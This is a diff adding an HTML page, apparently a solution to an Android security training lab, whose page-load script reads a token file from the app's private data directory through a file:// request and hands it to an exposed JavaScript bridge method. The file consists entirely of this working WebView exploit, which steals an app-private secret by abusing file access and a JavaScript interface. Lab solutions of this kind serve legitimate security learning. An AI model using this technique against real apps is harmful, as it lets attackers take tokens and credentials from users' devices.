@@ -1,0 +1,38 @@
+<html>
+<head>
+    <script>
+        function exploit() {
+            // Construct the file path to the token file
+            const tokenFile = "file:///data/data/io.hextree.attacksurface/files/token.txt";
+
+            // Use XMLHttpRequest to read the token file
+            const xhr = new XMLHttpRequest();
+            xhr.open('GET', tokenFile, true);
+
+            xhr.onreadystatechange = function () {
+                if (xhr.readyState === 4 && xhr.status === 200) {
+                    // Successfully read the token file
+                    const token = xhr.responseText.trim(); // Trim to remove any extra spaces or newlines
+                    console.log("Token read successfully: " + token);
+
+                    // Call the authCallback method via the JavaScript interface
+                    hextree.authCallback(token);
+                } else if (xhr.readyState === 4) {
+                    console.error("Failed to read token file. Status: " + xhr.status);
+                }
+            };
+
+            // Handle any errors
+            xhr.onerror = function () {
+                console.error("Error during XMLHttpRequest.");
+            };
+
+            // Send the request to read the file
+            xhr.send();
+        }
+    </script>
+</head>
+<body onload="exploit()">
+<h1>Loading...</h1>
+</body>
+</html>
